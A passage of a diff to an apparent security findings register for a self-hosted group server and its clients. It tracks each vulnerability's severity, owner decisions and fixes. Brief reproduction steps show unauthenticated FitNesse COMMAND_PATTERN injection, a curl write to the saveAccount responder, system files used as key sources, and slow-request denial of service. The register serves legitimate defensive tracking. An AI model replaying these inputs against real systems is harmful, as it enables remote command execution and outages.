-- Status: Accepted. round-3 crypto: 'as decided', data: 'changed as designed' (bad rows named, others sealed, no take-over until repaired, documented); one bad row still holds it off
-- Scope: Backend
-- Relevance: Accept: a failing row needs a damaged database; the take-over waits and names the row
-- Where: eds-core/.../managers/MasterKeyRotationManager.java (rewrap, stale)
-- Reproduction: Damage one trustee row's binding during a replacement: the job stops with 'Tag mismatch' every minute and never finishes.
-- To close it: Count and log failing rows, set them aside and let the operator finish knowingly; do not loop.
-- Re-found in round 6 (R6-CRYPTO-17): the same: one stuck row keeps the flip away and the old key loaded (documented)
-
-### R2-DATA-12 / R6-CRYPTO-14: EDS_RESEAL_ON_START reseals at every start while it is set
-
-- Severity: Info; SUSPECTED; caused by f9ed7aa8
-- Status: Accepted (owner, 2026-12-07): an operator switch; RUNNING.md already says once and to remove it afterwards. Before: Open. round-3 and round-4 data: unchanged, not reported again; code at feature/refactor: RowResealer.requested() has no one-shot guard
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: a left-set flag would reseal what a database writer changed; make EDS_RESEAL_ON_START one-shot (a value naming the start, refused a second time)
-- Where: eds-core/.../ManagementBean.java (loadMasterKey); model/RowResealer.java (requested)
-- Reproduction: Leave EDS_RESEAL_ON_START set in the deployment, change rows with SQL, wait for a restart: the changes are resealed with only WARN lines.
-- To close it: Require a value naming the start (nonce stored in a sealed setting after use), refuse to run twice with the same value.
-- Re-found in round 6 (R6-CRYPTO-14): the same: `RowResealer` stays armed while the variable stays set
-
-### R2-OPS-2: eds.sh fitnesse start runs FitNesse on every interface without authentication, which allows remote command execution as the developer
-
-- Severity: Medium; CONFIRMED
-- Status: Partly (f4b07f46); rest: OPS4-5. round-3 ops re-attack: mostly held (-lh, login for edit/test), partly broken: replace responder writes without auth (OPS3-2); round-4 ops: OPS-2 held
-- Scope: Ops
-- Relevance: Accept: left: OPS4-5 (FitNesse saveAccount); developer tooling only
-- Where: eds.sh (fitnesse start: java -jar fitnesse-standalone.jar -p); RUNNING.md FitNesse section
-- Reproduction: From the LAN save a FitNesse page defining COMMAND_PATTERN, mark it a test and GET ?test: the command runs as the developer.
-- To close it: Bind to loopback, require authentication, prefer command mode for suites, warn in RUNNING.md.
-
-### HTTP3-2: Three Members keep every stream place with downloads they never read, renewed each minute
-
-- Severity: Medium; CONFIRMED; caused by 974b6000
-- Status: Partly (3e24b752); rest: only HTTP4-4 (Accepted, Q15, 2026-12-06). Checked against the code on 2026-12-06: from one address or three the fair shares revoke (`testAFewAccountsCanNotKeepEveryPlace`: three Members, 6+5+5, the newcomer gets places until the shares are even); spread over 16 addresses nobody takes from anybody (`testSpreadOverEveryAddressIsTheAcceptedLimit`). round-4 re-attack: partly, from one source the fair share revokes but spread over 16 sources the victim gets 503 (HTTP4-4, same as BLACKBOX4-1)
-- Scope: Backend
-- Relevance: Accept: temporary denial of downloads by Members, no data loss; what is left (HTTP4-4) is an accepted limit (Q15)
+- Severity: Medium
+- Status: Partly (3e24b752); rest: HTTP4-4 (Accepted, Q15)
+- Relevance: Accept
 - Where: eds-core/.../stream/StreamLimit.java, ContentStreamer.java, RateFloor.java; DataService.java
 - Reproduction: Three Members open 6+6+4 downloads of a large object without reading, close and re-ask every 58 s; the Stone Administrator gets 503 on every download.
 - To close it: Count places per source and Member with history, a short first-byte grace, and a queue for freed places
 - Owner decision: fair shares of stream places are best effort (many accounts and addresses still win)
-- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: HTTP4-4/BLACKBOX4-1 held, admin 200 6/6 from 16 sources)
 
-### OPS3-2: FitNesse's replace responder writes pages without authentication despite the secure-write marks; COMMAND_PATTERN injection survives the lock-down
+#### HTTP4-2 / NEW-8 / R5-BBOX-5 / R6-HTTP-3 / R6-BBOX-2: Behind a proxy which isn't trusted (the new default), one client kept the 32 body places of all clients with ~3 one-byte bodies a second: fixed by byte shares in place of the count; left: one who really sends the share (0.4 to 3.4 Mbit/s by heap)
 
-- Severity: Low; CONFIRMED; caused by f4b07f46 (partial)
-- Status: Partly (e96ce24a); rest: OPS4-5. round-4 re-attack: held for page writers (replace etc. 404), partly: saveAccount still writes without login (OPS4-5)
-- Scope: Ops
-- Relevance: Accept: left: OPS4-5; developer tooling only
-- Where: eds.sh (fitnesse start); eds-testing/FitNesseRoot properties; RUNNING.md
-- Reproduction: With FitNesse started as eds.sh does, GET /EDS?responder=replace&replacementString=<!define COMMAND_PATTERN ...> without credentials; the page is changed (200).
-- To close it: Run suites in command mode, disable or gate every state-changing responder, add CSRF protection, document loopback-only use
-- Owner decision: FitNesse guard needs javac+jar at start; which responders to remove
-- Fix reviewed on iteration/round-2: d9235b94, 5c81a19e (F4 review: all 53 writers 404/401; CSRF with a logged-in browser remains F4-2)
-
-### BLACKBOX3-7: The claim of a fresh stone accepts a world-readable system file (e.g. /etc/os-release) as its MasterKey source
-
-- Severity: Low; CONFIRMED
-- Status: Partly (69da6e0b); rest: BLACKBOX4-3. round-4 re-attack: held for /etc/os-release, /etc/passwd, 0644 copies; broken for /proc/self/environ (BLACKBOX4-3)
-- Scope: Backend
-- Relevance: Accept: left: BLACKBOX4-3; only the operator with the claim code names the source
-- Where: eds-core/.../managers/MasterKeyManager.java (claim path); jce/MasterKeyFileMode.java
-- Reproduction: On a fresh stone with a claim code, POST /masterKey with url file:///etc/os-release; answered 200 MasterKey unlocked.
-- To close it: Refuse a request-named file: source readable by group or others, and/or low-entropy text sources
-- Owner decision: pseudo-filesystem/ownership refusals also for the starting source; exposed starting file only warns
-- Fix reviewed on iteration/round-2: 42796025 (F3 review: /proc/self/environ link refused)
-
-### AUTHZ4-2: A WRITE Member adds calendar entries for other people and room-wide days off: the stone checks only the kind, Rune places every entry by the people named in it
-
-- Severity: Medium; CONFIRMED; caused by independent (calendar permissions of round 2)
-- Status: Accepted (small groups: needs a hostile Member writing entries by hand). round-4 fix only on iteration/round-2 (57d7c494, 217864b7); feature/refactor Rune still places an event by its For list
-- Scope: Rune
-- Relevance: Accept: needs a Member crafting entries outside Rune's form; Rune shows them, the stone checks the kind
-- Where: webui/src/features/calendar-kinds.ts; components/calendar-pane.ts:861-917; FeatureManager.java:389-395
-- Reproduction: bob (WRITE) posts a calendar entry of kind event whose ICS names X-EDS-FOR alice,carol and X-EDS-DAY off: 200, shown in their columns and as a room day off.
-- To close it: In Rune and Tolk show an event only in its author's column without day off (or expose a plain for-others flag to the stone)
-- Fix reviewed on iteration/round-2: 57d7c494, 217864b7 (F3 review: held; reminders gap F3-3 fixed by 217864b7)
-
-### AUTHZ4-4 / R6-AUTHZ-10: A name given with a Unicode space takes a fresh turn of the login delay (before 00b80d9b it then waited for the account's turn while holding a passphrase place)
-
-- Severity: Low; CONFIRMED; caused by independent (placeFor of d106c886 kept the second admission inside the place)
-- Status: Accepted (small groups: the claimed bypass of the delay does not exist for existing accounts, the failure of the stored name is recorded with its real key; the place-holding effect could not be shown with 24 and 60 concurrent logins and is gone since 00b80d9b, where the delay is slept after every passphrase place is closed and the admission before the check no longer exists; reviewed 2026-12-04, 2026-12-05)
-- Scope: Backend
-- Relevance: Accept: no effect shown, so no change (the proof would also pass without it)
-- Where: AbstractManager.java:251-255, 1374-1385; LoginDelay.java:299-301
-- Reproduction (before 00b80d9b): Make alice's delay long, then send logins for alice+NBSP from the same source: each holds a passphrase place ~4.8 s and the admin's right login gets 503 busy. Since 00b80d9b the delay is slept after the place is closed and never refuses; what remains is the extra turn of the delay for the variant name (the key is trimmed, R6-AUTHZ-10), which slows a guesser only.
-- To close it: Key the delay by the normalised lookup form (the place part is closed by 00b80d9b)
-- Fix reviewed on iteration/round-2: ed39641d (F2 review: held by reading)
-- Re-found in round 6 (R6-AUTHZ-10): the same flaw (`AbstractManager :253-254` `trim(name)` against `foldedName :1334-1336` `String.trim`; the second admission of the stored name, which ran while a passphrase place was held, is gone with 00b80d9b)
-
-### AUTHZ4-8 / RUNE4-3: Rune's clearing of a copied recovery code can fail silently and wipes unrelated clipboard content
-
-- Severity: Low; SUSPECTED; caused by bc4f9a69
-- Status: Partly (2192daf2); rest: where the browser has not granted reading the clipboard the close empties it anyway (a decision: the secret is the greater harm), and the invite link and the status key use the clipboard directly
-- Scope: Rune
-- Relevance: Accept: the rest is a decision (the secret is the greater harm), written in RUNE.md and in the dialog (proposal of 2026-12-04; the owner may overrule)
-- Where: webui/src/secret-clipboard.ts clear; components/recovery-code-dialog.ts
-- Reproduction: Copy the recovery code and switch to another app; after 60 s writeText('') is refused without focus and the code stays on the clipboard.
-- To close it: Retry on focus/visibilitychange while copied; clear only if readText still equals the secret; word the UI as tries to empty
-- Fix reviewed on iteration/round-2: d0b7ecbd, b211b314 (F4 review: broken as F4-5, fixed by b211b314)
-
-### AUTHZ4-9: Tolk reads a group- or world-readable TOLK_PASSPHRASE_FILE with only a warning
-
-- Severity: Low; CONFIRMED; caused by 7a1f7b34
-- Status: Open (parked fix). code at feature/refactor: access.go:126 "It is still read", only a warning at :136
-- Scope: Tolk
-- Relevance: Owner decision: question: Tolk refuses an exposed TOLK_PASSPHRASE_FILE without an override? Now: warns and reads it
-- Where: eds-cli/internal/service/access.go:106-137
-- Reproduction: chmod 644 the TOLK_PASSPHRASE_FILE and run tolk: a warning is printed and the file is used.
-- To close it: Refuse when mode & 0o077 != 0 unless an explicit override is set
-- Owner decision: Tolk refuses an exposed TOLK_PASSPHRASE_FILE without override? (the owner backlog)
-- Also (F4-7, read in `feature/refactor`): an empty TOLK_PASSPHRASE_FILE is read as the passphrase "" without a word (access.go ContainerPassphrase); the error that follows is a wrong-passphrase answer. Info, same file.
-- Fix reviewed on iteration/round-2: 33abc91d, 88b1093b (F4 review: held; empty file F4-7 fixed by 88b1093b)
-
-### AUTHZ4-10: Dense scripts (CJK) are refused below 15 code points regardless of their entropy
-
-- Severity: Info; SUSPECTED
-- Status: Partly (the estimator of Wave 2: a dense letter counts as two for the length and is priced at 10 bits, so 8 hanzi meet the floor); rest: the owner's answer to the price. The code takes the proposal of the parked fix until the owner decides
-- Scope: Backend
-- Relevance: Owner decision: question: dense scripts priced at 10 bits a symbol and the 15 code point floor? Now: 8 hanzi meet the floor (a letter counts as two, costs 10 bits)
-- Where: EntropyVerifier.java:367, 650-663
-- Reproduction: A random 12-hanzi passphrase (~150 bits) is refused as too short.
-- To close it: Document it, or weight the length by script
-- Owner decision: dense scripts cost 10 bits per symbol, false refusals near the floor (the owner backlog)
-- Fix reviewed on iteration/round-2: 14d3e6b6, e6ea413c (F2 review: closed; cheap dense patterns F2-2 fixed by e6ea413c); applied to feature/refactor by hand with the machine rule of 4ef8a923
-
-### HTTP4-2 / NEW-8 / R5-BBOX-5 / R6-HTTP-3 / R6-BBOX-2: Behind a proxy which isn't trusted (the new default), one client keeps the 32 body places of all clients with ~3 one-byte bodies a second
-
-- Severity: Medium (re-rated from High by the owner, 2026-12-06); CONFIRMED; caused by ef28b7c4, 996f91e0
-- Status: Partly. Fixed at feature/refactor (HTTP4-2 increment): the count of 32 bodies of a source is gone (`PER_SOURCE`, `BodyGate.start/arrived`); a source holds a share of the bytes of each pool (a quarter of the pre-authentication and JSON pools, half of the large pool, never less than two bodies of the largest class, never more than the pool), a body takes its bytes as they arrive, so a one-byte body holds one byte and 100 slow one-byte logins from one source no longer refuse the next login (tests `testManySlowOneByteLoginsDoNotRefuseTheLoginOfTheSameSource`, `testSlowBodiesHoldNoThreadAndAreEnded`, `BodyGateTest`). The Caddy template has `request_buffers 17MiB` for ordinary bodies (verified with Caddy 2.11.9: a body sent a byte at a time reached the stone only when complete, a 20 MiB upload through the upload handle still streamed). Left, as an accepted limit tied to the trusted-proxy mechanism (2.1, AVAIL-2R): behind a proxy which is not trusted the group is one source, and one client who really sends the share of the pre-authentication pool (0.5, 1, 2, 4 MiB per 10 s at 128 m, 256 m, 512 m, 1 g: 0.4, 0.8, 1.7, 3.4 Mbit/s) keeps every login of the group answered 503 while he sends; the JSON share (2 to 16 MiB per 60 s, 0.3 to 2.2 Mbit/s) does the same for every authenticated call with a body. Pinned by `testASourceWhichSendsItsWholeShareIsRefused`; written in SECURITY.md and RUNNING.md. **Re-rated from High to Medium by the owner (2026-12-06) and the residual accepted as a limit for 2.0** (the free attack is gone, what is left costs real bandwidth, loses no data and ends with the sender): a sender who really sends bytes holds his source's pre-authentication share; tied to the trusted-proxy mechanism (2.1).
-- Scope: Backend
-- Relevance: Accept: temporary denial of service behind an untrusted proxy, no data loss; the byte shares are done and the rest is accepted by the owner (2026-12-06); closes with the topic 'Simple source-independent limits on slow bodies and downloads' (no renewable grace); the trusted-proxy default stays an owner decision; the Caddy part is Ops
+- Severity: Medium
+- Status: Partly (the byte shares of this increment); rest: a client who really sends a share keeps the group's bodies of that pool refused behind an untrusted proxy (trusted-proxy mechanism, 2.1; re-rated to Medium by the owner on 2026-12-06 and accepted as a limit)
+- Relevance: Accept
 - Where: BodyGate.java (`take`, `give`, `share`); BodyReceiver.java (`Pending.handle`, `release`); SourceFilter/TrustedProxies; stone Caddy template
 - Reproduction: Through a streaming proxy keep 32 login bodies of Content-Length 100 open with one byte each, each replaced by a new one every 10 s: the other clients' bodies get 503.
 - To close it: done: byte shares in place of the count, Caddy example buffers non-upload bodies, the shared share is in the docs. What is left closes only with the trusted-proxy mechanism (2.1 candidate, AVAIL-2R)
 - Owner decision: trusted-proxy default (none now) or a precise mechanism (the owner backlog)
-- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: per-source count gone; POST to content via nginx F1-2 fixed by fa65b8d9)
-- Re-found in round 5 (R5-BBOX-5): PoC blackbox/slow.py from one address: 10 slow bodies answer 200, 40 give 503 for every request of that address (`/version` included) until the stone ends the bodies (10 s grace, then the pace floor), and the attacker repeats; 25 wrong passphrases at `carol` take her next login 1.9 s, at the cap 5 s. `X-Forwarded-For` from an untrusted peer is ignored correctly (three spoofed values did not escape the delay) and warned once. Reviewer: keep the defaults, make `stone check` and the start log warn when the stone sees `X-Forwarded-For` or a private peer address and no proxy is listed, make PER_SOURCE a setting; re-triage after the deployment decision (Low, Medium if a public proxy without body buffering forwards to it).
-- Re-found in round 6 (R6-HTTP-3): behind an untrusted proxy the whole group is one source for bodies and pre-AUTH sockets (PER_SOURCE 32, `SocketHub` MAX_WAITING_PER_SOURCE 8, empty trusted list); new idea only: show the state "proxy not trusted" in the status and `/q/health`
-- Re-found in round 6 (R6-BBOX-2): all three effects (sockets, bodies, the named login) are in rows (AVAIL-2R, AVAIL-3, R2-HTTP-6); the proxy-help wording is in "To close it"
-- Facet from the closing of HTTP4-1 (bb951ba0, final review F3; closed by the byte shares: one source holds its share only, not the whole JSON pool): one source still held up to 32 bodies, so from one address 32 x 1 MiB fills the whole JSON pool at `-Xmx512m` (42 to 60 s, repeated: every authenticated JSON call, `updateMember` and thumbnails get 503), and 32 large bodies the large pool (130 s). The login is out of the JSON and large floods (its own pool) but not out of its own: the pre-authentication pool is 8 MiB at `-Xmx512m`, a source holds at most 32 bodies of 64 KiB (2 MiB), so about four sources keep it full for 10 seconds at a time and every login gets 503 meanwhile (REVIEW.md F-NEW-1, which called it Medium and the pool without a share per source: the count of 32 bodies is the share; behind an untrusted proxy all clients are one source, which is then held to 2 MiB). Written in SECURITY.md; the other classes are not out of it. Written in SECURITY.md and RUNNING.md. The close is the same as above: a share of the bytes per source in place of the count of places, with the trusted-proxy mechanism (2.1 candidate); keeping the large class for the authenticated is a 2.1 candidate too.
 
-### HTTP4-3 / OPS4-2: The nginx template spools any anonymous body up to 1100 MB to disk before the stone refuses it at 16 MiB
+#### AVAIL-4 / R6-HTTP-9 / R8-HTTP-8: No read/idle timeout and no connection cap: slow-request (slowloris) connections stay open indefinitely
 
-- Severity: Medium; CONFIRMED; caused by 996f91e0
-- Status: Partly (e42c5585, 6cdf603a); rest: see details. topic5 review: 1100m now only on the GET/PUT content location, 17m elsewhere; rest F1-4: 17 MiB per connection still spooled, no limit_conn at feature/refactor
-- Scope: Ops
-- Relevance: Accept: left: 17 MiB per connection still spooled, no limit_conn in the nginx template; proxy template, operations not yet discussed
-- Where: accessories/podman/stone helpProxy (nginx server block)
-- Reproduction: POST /api/v1/members/login through the nginx template with Content-Length 1153433600: nginx writes it to client_temp before the stone's 413.
-- To close it: client_max_body_size 17m in location / and 1100m only for the content upload; client_body_timeout and limit_conn per address
-- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: F1-4 residual fixed by limit_conn in fa65b8d9)
+- Severity: Low
+- Status: Partly (703ce1c1, 996f91e0); rest: BLACKBOX4-9
+- Relevance: Accept
+- Where: eds-quarkus/src/main/resources/application.properties (idle/read timeouts; no connection cap, no header deadline)
+- Reproduction: Open connections and send an incomplete request head a byte at a time; a head trickled a byte every 50 s was still open after 152 s.
+- To close it: A header-read deadline (not possible with current Vert.x) or make the proxy templates' header timeouts and a per-address connection cap a documented requirement
+- Owner decision: header read deadline not possible with current Vert.x (mitigated in proxy templates): accept?
 
-### HTTP4-4 / BLACKBOX4-1: The fair share of stream places is defeated by spreading the places over sources: one place per address keeps everybody else out
+#### INPUT-4 / R6-AUTHZ-8: Circle names are an existence oracle across the stone
 
-- Severity: Medium; CONFIRMED; caused by 3e24b752
-- Status: Accepted (Q15, owner, 2026-12-06). Code at feature/refactor: `StreamLimit.fairShare` compares sources first, then Members only within the asker's own source; the parked fix (78d4315d, fa65b8d9) is not taken. What remains and is accepted: a few Members (3 are enough, 16 never-read downloads as 6+5+5) who spread their places over 16 addresses, one place per address, keep every newcomer's stream (download or upload of content) answered 503 for as long as they renew them (each ends by itself after about a minute and is asked for again). It needs 16 addresses, which behind an untrusted proxy are one source, so it can only happen with a trusted proxy or from direct clients (an IPv6 range gives them cheaply). Only streams are refused: streams hold at most 16 of the 30 connections and the logins, reads and writes take their own (checked 2026-12-06 when AVAIL-1 was closed). Pinned by `StreamLimitTest.testSpreadOverEveryAddressIsTheAcceptedLimit`; written in `SECURITY.md` ("Places of the streams") and `RUNNING.md` (stream limits, "The limits which stay"). The answer is the proxy's rate limit by address; the 2.1 trusted-proxy mechanism helps the same way
-- Scope: Backend
-- Relevance: Accept: temporary denial of streams by Members over many addresses, no data loss, everything else works; accepted by the owner (Q15) as a documented limit for 2.0
-- Where: eds-core/.../stream/StreamLimit.java:253-266, 330-345 fairShare; TrustedProxies key
-- Reproduction: Three Members hold 16 never-read downloads, one from each of 16 addresses: the admin's download from another source gets 503 10/10.
-- To close it: Compare Members stone-wide when no source holds two more; IPv6 /56 or /48 key for this limit
-- Owner decision: answered (Q15, 2026-12-06): accepted as a documented limit for 2.0
-- Fix reviewed on iteration/round-2: 78d4315d (F1 review: held, 6/6 served)
+- Severity: Low
+- Status: Open
+- Relevance: Owner decision
+- Where: eds-core/.../managers/ProcessCircleManager.java (name conflict on create and rename)
+- Reproduction: POST /circles or PUT /circles/{id} with a guessed name tells whether a Circle of that name exists anywhere on the stone.
+- To close it: Scope uniqueness to the creator, or accept it as documented; rate-limit both operations
+- Owner decision: accept stone-wide unique Circle names (existence oracle)? (report: or accept the documented open item)
 
-### HTTP4-7 / BLACKBOX4-10: The answers of the body reception and of failures don't match the contract (408/411 with returnCode 406, no 408/411/413/503 in openapi, raw constraint violation)
+#### R2-HTTP-7 / R5-BBOX-2 / R6-BBOX-3: Readiness says 'EDS is ready' while the stone is locked
 
-- Severity: Low; CONFIRMED; caused by 996f91e0, 4afcf2c6
-- Status: Accepted (documented: 9981f470; the 408 and 411 answers keep returnCode 406 in the body)
-- Scope: Backend
-- Relevance: Accept: documented in the overview; changing the codes is a contract change after the model freeze (owner question open, the default stands)
-- Where: BodyReceiver.java:268-269; BodyLimit.java:165-167; FailureMapper; openapi.json
-- Reproduction: Send a slow body (HTTP 408, returnCode 406), a chunked body (411, 406), or POST /members/login with body null (400 naming login.arg0).
-- To close it: Document 408/411/413/503, matching return codes, name the stone-wide budget, map ConstraintViolationException to an EDS answer
-- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: held; F1-5 leftovers fixed by fa65b8d9)
+- Severity: Low
+- Status: Open
+- Relevance: Owner decision
+- Where: eds-core/.../EDSHealthCheck.java (settings.isReady only); RUNNING.md readiness
+- Reproduction: Start a stone with accounts and no MasterKey source; GET /q/health on the management port answers UP 'EDS is ready' while requests answer 'EDS is locked'.
+- To close it: Report DOWN (or a separate locked check) while the MasterKey is not loaded.
+- Owner decision: readiness (health) while the stone is locked: report not ready?
 
+#### BLACKBOX3-7: The claim of a fresh stone accepts a world-readable system file (e.g. /etc/os-release) as its MasterKey source
 
-### DATA4-2: Any Member can block every passphrase login of the stone for a minute at a time (own Member row held FOR SHARE while a delete of a Circle waits)
+- Severity: Low
+- Status: Partly (69da6e0b); rest: BLACKBOX4-3
+- Relevance: Accept
+- Where: eds-core/.../managers/MasterKeyManager.java (claim path); jce/MasterKeyFileMode.java
+- Reproduction: On a fresh stone with a claim code, POST /masterKey with url file:///etc/os-release; answered 200 MasterKey unlocked.
+- To close it: Refuse a request-named file: source readable by group or others, and/or low-entropy text sources
+- Owner decision: pseudo-filesystem/ownership refusals also for the starting source; exposed starting file only warns
 
-- Severity: Medium; CONFIRMED; caused by d106c886
-- Status: Accepted (owner, 2026-12-07): for 2.0, fix in 2.1; needs a hostile Member and the non-default login lock; the NOWAIT delete of 58710626 is the reviewed fix. Before: Open (parked fix). round-4 fix only on iteration/round-2 (58710626: eds_attempts table, NOWAIT delete)
-- Scope: Backend
-- Relevance: Accept (owner, 2026-12-07; was Fix if cheap). Earlier: Fix if cheap: temporary block of logins by a Member, only with the non-default lock (eds.auth.max.failed.attempts > 0), no data loss; the topic 'Simple source-independent limits on slow bodies and downloads' bounds the slow upload which holds it; the NOWAIT delete of 58710626 closes it
-- Where: ProcessCircleManager.java:358-367; CommonDao.java:453-465, 1060-1086 beginAttempt
-- Reproduction: With max failed attempts > 0, alice deletes a Circle with a slow upload in it; logins for alice from 4 sources hold all passphrase places; everyone else gets 503.
-- To close it: Count attempts outside eds_members or with NOWAIT/lock_timeout; do not wait for content rows while holding the requester's row
-- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed, 0.2 s logins)
+#### R5-AUTHZ-4 / R6-AUTHZ-3 / R8-DATA-3: A pending invitation into a Circle is deleted silently when the Circle Secret rotates; the invitee's acceptance succeeds without the Circle
 
-### DATA4-3: Two administrators who delete each other deadlock; the Stone Administrator's deletion is the one rolled back
-
-- Severity: Low; CONFIRMED; caused by d106c886
-- Status: Accepted (small groups: two administrators deleting each other; nothing lost). round-4 fix only on iteration/round-2 (58710626)
-- Scope: Backend
-- Relevance: Accept: needs two administrators deleting each other at once; one is refused, nothing lost
-- Where: eds-core/.../managers/ProcessMemberManager.java:907-932 processDeleteAsAdmin
-- Reproduction: The Stone Administrator deletes opsadmin while opsadmin deletes the Stone Administrator: 40P01 deadlock, the Stone Administrator's request is answered conflict.
-- To close it: Refuse by role before any lock, or take the two Member rows in ID order
-- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed)
-
-### RUNE4-1: Repeating calendar events written by one Member freeze every Member's Rune for tens of seconds after each login, every 30 minutes and after each change
-
-- Severity: Medium; CONFIRMED; caused by independent (missed by 90aad708)
-- Status: Accepted (small groups: hostile Member needed). round-4 fix only on iteration/round-2 (d0b7ecbd, 1eb1433e)
-- Scope: Rune
-- Relevance: Accept: needs a hostile Member writing crafted repeating events
-- Where: webui/src/features/calendar.ts:116-133, 580-621; reminders.ts:56-124
-- Reproduction: bob adds 40 events with DTSTART;TZID year 1000 and RRULE:FREQ=MONTHLY; the admin's tab is unresponsive 39 s after login.
-- To close it: Arithmetic skip-ahead for all rules and COUNT, cached Intl formats, a total step budget per pass, yield between rooms
-- Fix reviewed on iteration/round-2: d0b7ecbd, 057bde81, 1eb1433e, 988b01bf (F4 review: broken as F4-1 day-32 bypass, fixed by 1eb1433e, 988b01bf)
-
-### RUNE4-7: The location pane reads every track entry of the last day, and a READ Member can add them without limit
-
-- Severity: Low; SUSPECTED
-- Status: Accepted (small groups: hostile Member needed). round-4 change only on iteration/round-2 (057bde81 per-member cap)
-- Scope: Rune
-- Relevance: Accept: needs a hostile Member adding tracks without end
-- Where: webui/src/components/location-pane.ts:72-73; features/declarations/location.json
-- Reproduction: A READ Member adds ~50,000 track entries over the socket; every Member opening the location pane downloads and decodes them all.
-- To close it: Fetch tracks only for the opened Member, newest first with a bound; per-Member cap in the declaration
-- Owner decision: track 60 an hour default right? (the owner backlog)
-- Fix reviewed on iteration/round-2: 057bde81 (F3 review: per-Member rate held; pane still reads all tracks)
-
-### F4-3: Rune and Tolk read entries by different rules: the `at` of a position, very large numbers, deep nesting
-
-- Severity: Low; CONFIRMED on the parked tree (PoC `.f4/shape-poc.ts` and the Go twin over `shape-cases.json`: 10 of 24 crafted cases differ; all 57 shared examples agree); in `feature/refactor` for `at` by reading both checks
-- Status: Accepted (small groups: hostile Member needed). parked fix 6b0dc415 (the F4 review of 770ae229 found it; related to RUNE4-6)
-- Scope: Rune (touches Tolk)
-- Relevance: Accept: needs a hostile Member writing entries by hand; one client shows what the other hides, nothing is lost or readable that was not
-- Where: webui/src/features/location.ts:28 (`Date.parse`); eds-cli/internal/features/location.go:38 (`time.Parse(time.RFC3339, ...)`); Tolk's JSON decoding of entries (numbers beyond float64, nesting beyond 10,000)
-- Reproduction: Write positions with `"at"` as `"2026-11-15"`, `"2026"`, `"2026-02-30T10:00:00Z"`, `"2026-11-15t10:00:00z"` (Rune reads, Tolk damaged) or `"2026-11-15T10:00:00+24:00"` (the other way round); any entry with `1e400` or nesting deeper than 10,000 in an unknown field (Rune reads, Tolk damaged).
-- To close it: One strict rule for `at` in both (RFC 3339 with `Z` or an offset within 23:59, a real calendar date; in Rune a pattern and a round-trip, not `Date.parse`); Tolk decodes with `UseNumber` and both apply one depth limit; the cases go into shapes-examples.json.
-- Not re-run on `feature/refactor`: the number and nesting cases (the decoders are the parked tree's); the `at` difference is read from both sources there.
-
-### F4-4: The same RRULE repeats differently in Rune and Tolk (INTERVAL, COUNT, UNTIL read by different rules)
-
-- Severity: Low; CONFIRMED on the parked tree (PoC `.f4/rule-poc.ts` and the Go test of the same lines); in `feature/refactor` by reading both parsers
-- Status: Accepted (small groups: hostile Member needed). parked fix 1eb1433e (one grammar for both)
-- Scope: Rune (touches Tolk)
-- Relevance: Accept: needs a hostile Member writing an event by hand; the room's calendar says different things to Rune and Tolk users, nothing else
-- Where: webui/src/features/calendar.ts:242-250 (`Number()`, a prefix pattern for UNTIL); eds-cli/internal/features/calendar.go:333-339 (`strconv.Atoi`, a full match of the time)
-- Reproduction: `FREQ=DAILY;INTERVAL=2.9`, `COUNT=1e3`, `COUNT= 3`, `UNTIL=20261231X`: Rune reads an interval, a count and an end; Tolk reads every day, forever, for all four. `UNTIL=20261399` is taken by both as 2026-13-99.
-- To close it: One grammar: digits only for INTERVAL and COUNT, a full and valid date or date-time for UNTIL, else the rule is unknown in both; a shared example set like shapes-examples.json.
-
-### OPS4-3: stone help masterkey tells every stone to run masterkey generate --next; each gets a different next MasterKey and all but one lock at the take-over
-
-- Severity: Medium; CONFIRMED; caused by independent (help text from 9d98cab1)
-- Status: Partly (fa5e8549, aa4c4c1d); rest: TOPIC6-6. topic6 review: texts fixed (made ONCE, SAME file); rest TOPIC6-6: no early server ERROR, MasterKey.java:832 still answers "try again"
-- Scope: Ops
-- Relevance: Accept: left: TOPIC6-6; several stones on one database, operations not yet discussed
-- Where: accessories/podman/stone:601-611 helpMasterKey; MasterKey.java:832 "loads it: try again"
-- Reproduction: Two stones on one database each run generate --next and restart, then north runs masterkey rotate: the other stone answers 591 "try again", then locks.
-- To close it: Help: generate once and copy the file; rotate prints a fingerprint; server logs an ERROR when the NEXT row doesn't match the stone's next source
-- Fix reviewed on iteration/round-2: 547a3dba (fingerprint; F4 review: not re-attacked)
-
-### OPS4-4: stone check reports [OK] for trusted-proxy lists which trust everybody or every process of the host (0.0.0.0/0, ::/0, ::ffff:127.0.0.1, own address)
-
-- Severity: Low; CONFIRMED; caused by ef28b7c4
-- Status: Accepted (small groups: operations, parked). round-4 fix only on iteration/round-2 (547a3dba, 217ce0ee)
-- Scope: Ops
-- Relevance: Accept: stone check of the trusted-proxy list; operations not yet discussed
-- Where: accessories/podman/stone:1179-1204 trustsThisHost; SourceFilter start warning
-- Reproduction: EDS_TRUSTED_PROXIES=0.0.0.0/0 (or the host's LAN address) and stone check: [OK] Trusts the proxies.
-- To close it: Flag ranges containing loopback, prefixes shorter than /8 (v4) or /32 (v6), mapped forms and the host's own addresses
-- Fix reviewed on iteration/round-2: 547a3dba, 217ce0ee (F4 review: hex mapped forms F4-6 fixed by 217ce0ee)
-
-### OPS4-5: FitNesse's saveAccount responder writes a password file into eds-testing/ without the login; the lock-down list and eds.sh's check don't cover it
-
-- Severity: Low; CONFIRMED; caused by e96ce24a
-- Status: Accepted (small groups: developer tooling only). code at feature/refactor: plugins.properties Responders= lists only the five responders, no saveAccount
-- Scope: Ops
-- Relevance: Accept: FitNesse, developer tooling only
-- Where: eds-testing/plugins.properties:9; eds.sh:1092
-- Reproduction: curl -u eds:whatever -d 'changePassword=1&...' 'http://127.0.0.1:2080/?responder=saveAccount': 303 and eds-testing/passwords.txt written.
-- To close it: Map saveAccount and account to NotFoundResponder, check them in eds.sh, ignore passwords.txt in git
-- Fix reviewed on iteration/round-2: d9235b94 (F4 review: held; CSRF F4-2 addressed by 5c81a19e)
-
-### F4-2: FitNesse started by eds.sh: while the developer's browser holds the login, any web page can save a page with a COMMAND_PATTERN and run it
-
